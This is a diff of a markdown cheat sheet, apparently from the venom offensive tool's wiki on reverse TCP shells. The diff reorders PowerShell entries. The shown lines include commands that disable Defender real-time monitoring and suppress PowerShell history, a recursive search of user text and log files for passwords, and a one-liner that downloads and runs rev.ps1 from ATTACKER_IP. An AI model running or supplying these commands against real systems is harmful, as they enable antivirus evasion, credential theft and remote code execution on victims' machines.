@@ -590,22 +590,6 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|Disable AV Real time Monitoring|🚶 UserLand|powershell|
-
-    Set-MpPreference -DisableRealtimeMonitoring $True
-
-<br /><br />
-
-|Description|Privileges|Interpreter|
-|---|---|---|
-|Disable PowerShell command logging|🚶 UserLand|powershell|
-
-    Set-PSReadlineOption –HistorySaveStyle SaveNothing
-
-<br /><br />
-
-|Description|Privileges|Interpreter|
-|---|---|---|
 |Search for paswords inside text (txt) or log (log) files recursive|🚶 UserLand|cmd + powershell|
 
     cd $Env:USERPROFILE|findstr /s /I "passw" *.txt *.log >> $Env:TMP\passwd.txt;cd $Env:USERPROFILE|findstr /s /I "login" *.txt *.log >> $Env:TMP\passwd.txt;Get-Content $Env:TMP\passwd.txt;Remove-Item $Env:TMP\passwd.txt -Force
@@ -617,6 +601,22 @@
 |Powershell Constrained Language Bypass|🚶 UserLand|powershell|
 
     powershell -v 2 -command "IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/rev.ps1')"
+
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Disable AV Real time Monitoring|🚶 UserLand|powershell|
+
+    Set-MpPreference -DisableRealtimeMonitoring $True
+
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Disable PowerShell command logging|🚶 UserLand|powershell|
+
+    Set-PSReadlineOption –HistorySaveStyle SaveNothing
 
 <br /><br />
 
@@ -643,7 +643,7 @@
     cmd /R echo Y | powershell Set-ExecutionPolicy Unrestricted -Scope CurrentUser
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**
-<br /><br />
+<br /><br /><br />
 
 ### :octocat: Auxiliary-Modules
 
